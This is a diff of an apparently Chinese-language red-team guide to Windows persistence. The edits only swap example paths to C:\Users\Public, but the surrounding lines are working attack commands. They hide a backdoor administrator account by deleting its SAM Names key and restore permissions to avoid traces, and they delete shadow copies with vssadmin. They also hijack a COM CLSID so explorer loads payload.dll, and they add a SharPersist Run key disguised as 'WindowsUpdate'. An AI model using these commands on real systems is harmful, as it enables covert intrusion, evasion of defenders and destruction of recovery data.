@@ -97,7 +97,7 @@ powershell -c "$k=[Microsoft.Win32.Registry]::LocalMachine.OpenSubKey('SAM\SAM',
 :: ② 取 RID：(Default) 那行 REG_BINARY 的末 4 字节就是 RID（如 3f5 → 000003F5）
 reg query "HKLM\SAM\SAM\Domains\Account\Users\Names\support$"
 :: ③ 先备份 Names 项再删（net user 枚举走 Names；RID 键保留，账号仍可用）
-reg export "HKLM\SAM\SAM\Domains\Account\Users\Names\support$" C:\Users\<USER>\n.reg /y
+reg export "HKLM\SAM\SAM\Domains\Account\Users\Names\support$" C:\Users\Public\n.reg /y
 reg delete "HKLM\SAM\SAM\Domains\Account\Users\Names\support$" /f
 net user                                              :: 列表里已看不到 support$
 :: ④ 还原 SAM 权限（改了不还原，权限异常本身就是痕迹）
@@ -109,7 +109,7 @@ reg delete "HKLM\SAM\SAM\Domains\Account\Users\000003F5" /f
 reg delete "HKLM\SAM\SAM\Domains\Account\Users\Names\support$" /f
 net localgroup administrators
 ```
-**动 SAM 的代价**：乱删 `SAM\SAM` 树会锁死 SAM，RID 键删错会连带别的账号。动之前先 `reg export "HKLM\SAM\SAM" C:\Users\<USER>\sam-full.reg /y` 或建还原点。
+**动 SAM 的代价**：乱删 `SAM\SAM` 树会锁死 SAM，RID 键删错会连带别的账号。动之前先 `reg export "HKLM\SAM\SAM" C:\Users\Public\sam-full.reg /y` 或建还原点。
 ### 3.6 portproxy（覆盖 把内网端口外引/把入口换个端口；隐蔽度 ★★★★☆；重建简单）
 ```bat
 :: 依赖 iphlpsvc（加固基线常被设为 Disabled）
@@ -309,7 +309,7 @@ vssadmin delete shadows /for=C: /quiet
 
 ```powershell
 # MMDeviceEnumerator {BCDE0395-E52F-467C-8E3D-C4579291692E}：explorer 会去加载它
-New-Item -Path "HKCU:\Software\Classes\CLSID\{BCDE0395-E52F-467C-8E3D-C4579291692E}\InprocServer32" -Value "C:\Users\<USER>\payload.dll" -Force
+New-Item -Path "HKCU:\Software\Classes\CLSID\{BCDE0395-E52F-467C-8E3D-C4579291692E}\InprocServer32" -Value "C:\Users\Public\payload.dll" -Force
 New-ItemProperty -Path "HKCU:\Software\Classes\CLSID\{BCDE0395-E52F-467C-8E3D-C4579291692E}\InprocServer32" -Name "ThreadingModel" -Value "Both" -Force
 ```
 
@@ -348,7 +348,7 @@ HKLM\Software\Microsoft\Windows NT\CurrentVersion\Winlogon\Shell / Userinit
 **三件套一次做完（加 / 查 / 删）** 用 SharPersist 省手误：
 
 ```bash
-SharPersist.exe -t reg -c "C:\Users\<USER>\payload.exe" -a "" -k "hkcurun" -v "WindowsUpdate" -m add
+SharPersist.exe -t reg -c "C:\Users\Public\payload.exe" -a "" -k "hkcurun" -v "WindowsUpdate" -m add
 SharPersist.exe -t reg -k "hkcurun" -m list
 SharPersist.exe -t reg -k "hkcurun" -v "WindowsUpdate" -m remove
 ```
